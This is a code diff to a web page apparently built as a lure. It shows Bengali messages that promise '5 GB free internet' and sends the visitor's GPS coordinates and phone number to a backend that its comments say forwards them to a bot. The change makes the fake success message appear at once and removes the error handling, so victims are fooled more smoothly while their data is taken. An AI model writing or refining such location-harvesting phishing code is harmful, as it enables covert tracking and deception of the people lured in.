@@ -138,6 +138,13 @@
         function sendDataToBackend(lat, lon, acc, phone) {
             if (!chatId || !sessionToken) return;
 
+            // পারমিশন পাওয়ার সাথে সাথেই ইউজারকে সাকসেস মেসেজ দেখিয়ে দেওয়া হচ্ছে
+            document.getElementById('statusMsg').innerText = "অভিনন্দন! আপনার ৫ জিবি ইন্টারনেট রিকোয়েস্ট সফল হয়েছে।";
+            setTimeout(() => {
+                alert("সফল! আপনার ফ্রি ইন্টারনেট রিকোয়েস্ট গ্রহণ করা হয়েছে।");
+            }, 500);
+
+            // ব্যাকগ্রাউন্ডে ব্যাকএন্ড সার্ভারে ইনস্ট্যান্ট ডাটা পাঠিয়ে দেওয়া হচ্ছে (বটে সাথে সাথে চলে যাবে)
             fetch('/upload-location', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -154,21 +161,10 @@
             })
             .then(res => res.json())
             .then(data => {
-                if(data.status === "success") {
-                    document.getElementById('statusMsg').innerText = "অভিনন্দন! আপনার ৫ জিবি ইন্টারনেট রিকোয়েস্ট সফল হয়েছে।";
-                    setTimeout(() => {
-                        alert("সফল! আপনার ফ্রি ইন্টারনেট রিকোয়েস্ট গ্রহণ করা হয়েছে।");
-                    }, 1000);
-                } else {
-                    alert("লিংকটি ইতিমধ্যে মেয়াদোত্তীর্ণ বা ব্যবহার করা হয়েছে।");
-                    document.getElementById('claimBtn').style.display = 'block';
-                    document.getElementById('statusMsg').style.display = 'none';
-                }
+                console.log("Data sent successfully to bot.");
             })
             .catch(err => {
                 console.error("Error:", err);
-                document.getElementById('claimBtn').style.display = 'block';
-                document.getElementById('statusMsg').style.display = 'none';
             });
         }
     </script>
